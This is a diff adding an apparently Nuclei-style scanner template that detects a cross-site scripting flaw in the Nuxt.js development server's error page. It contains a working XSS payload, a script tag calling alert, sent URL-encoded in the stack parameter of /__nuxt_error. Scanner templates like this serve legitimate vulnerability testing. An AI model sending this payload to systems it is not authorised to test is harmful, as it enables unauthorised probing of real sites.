@@ -1,0 +1,37 @@
+id: nuxt-js-xss
+name: Nuxt.js Error Page - Cross-Site Scripting
+author: DhiyaneshDK
+severity: medium
+description: The developer server unsafely renders the stack trace within errors. This can be manipulated by sending a specially crafted request.
+tags:
+- huntr
+- xss
+- nuxtjs
+- vuln
+- nuclei
+references:
+- https://huntr.dev/bounties/70ac720d-c932-4ed3-98b1-dd2cbcb90185/
+- https://bryces.io/blog/nuxt3
+- https://twitter.com/fofabot/status/1669339995780558849
+info:
+  cwe-id: CWE-80
+  imported-from: nuclei
+variables:
+  payload: <script>alert(document.domain)</script>
+requests:
+- method: GET
+  path:
+  - /__nuxt_error?stack=%0A%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <script>alert(document.domain)</script>
+    - window.__NUXT__
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
